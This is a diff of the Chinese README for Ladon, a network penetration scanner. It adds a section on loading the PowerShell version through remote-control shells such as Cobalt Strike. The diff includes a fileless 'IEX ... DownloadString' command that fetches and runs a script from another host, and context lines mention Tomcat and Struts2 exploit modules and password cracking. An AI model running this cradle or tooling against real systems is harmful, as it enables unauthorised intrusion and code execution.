@@ -24,7 +24,7 @@ ID | 主题 |  URL
 4 | Exp生成器使用 | https://github.com/k8gege/Ladon/wiki/LadonExp-Usage
 5 | 高度自定义插件 | https://github.com/k8gege/Ladon/wiki/Ladon-Diy-Moudle
 6 | 外部模块参考 | https://github.com/k8gege/K8CScan/wiki
-7 | PowerLadon | 兼容win7-win10 PowerShell，无需指定.net或powershell版本
+7 | PowerLadon | https://github.com/k8gege/Ladon/wiki/PowerLadon-Usage
 8 | 跨平台使用 | 目前有python版的Cscan但功能少，后续可能通过mono跨平台
 9 | 漏洞演示视频 | https://github.com/k8gege/K8CScan/tree/master/Video
 
@@ -65,6 +65,7 @@ Ladon一款用于大型网络渗透的多线程插件化综合扫描神器，含
 
 Ladon.exe可在安装有.net 2.0及以上版本Win系统中使用(Win7后系统自带.net)<br>
 如Cmd、PowerShell、远控Cmd、WebShell等，以及Cobalt Strike内存加载使用<br>
+Ladon.ps1完美兼容win7-win10 PowerShell，不看版本可远程加载实现无文件渗透<br>
 
 ### 奇葩条件
 
@@ -178,7 +179,7 @@ ID | 模块名称 |  功能说明
 7 | TomcatExp 	|	Tomcat漏洞利用(CVE-2017-12615)<br>
 8 | Struts2Poc	|	Struts2漏洞检测(S2-005/S2-009/S2-013/S2-016/S2-019/S2-032/DevMode)<br>
 
-#### 0x006 加密解密
+#### 0x005 加密解密
 例子: Ladon 字符串 EnHex<br>
 例子: Ladon EnHex (批量str.txt)<br>
 
@@ -293,3 +294,31 @@ http://192.168.1.8:7001/console weblogic k8gege<br>
 因Rar压缩包只需一个密码,故只需pass.txt,注意中文密码需将txt保存为Ansi编码<br>
 命令: Ladon test.rar RarScan<br>
 
+## PowerLadon
+PowerLadon完美兼容win7-win10 PowerShell，对于不支持.net程序插件化的远控，可使用<br>
+PowerShell版,也可CMD命令行下远程加载内存实现无文件扫描，模块加载后用法和EXE一致。<br>
+
+#### 0x001 PowerShell本地加载<br>
+适用于支持PowerShell交互远控或Shell，如Cobalt Strike
+```bash
+> powershell 
+> Import-Module .\Ladon.ps1
+> Ladon OnlinePC
+```
+<img src=https://k8gege.github.io/k8img/Ladon/PowerLadon.gif></img>
+
+#### 0x002 Cmd本地加载
+适用于还没跟上时代的远控或Shell只支持CMD交互
+```bash
+> powershell Import-Module .\Ladon.ps1;Ladon OnlinePC
+```
+<img src=https://k8gege.github.io/k8img/Ladon/ps/CmdPSLadon.gif></img>
+
+#### 0x003 Cmd远程加载
+适用于还没跟上时代的远控或Shell只支持CMD交互
+```bash
+> powershell "IEX (New-Object Net.WebClient).DownloadString('http://192.168.1.5:800/Ladon.ps1'); Ladon OnlinePC"
+```
+<img src=https://k8gege.github.io/k8img/Ladon/ps/CmdPSRemoteLadon.gif></img>
+
+End!!!
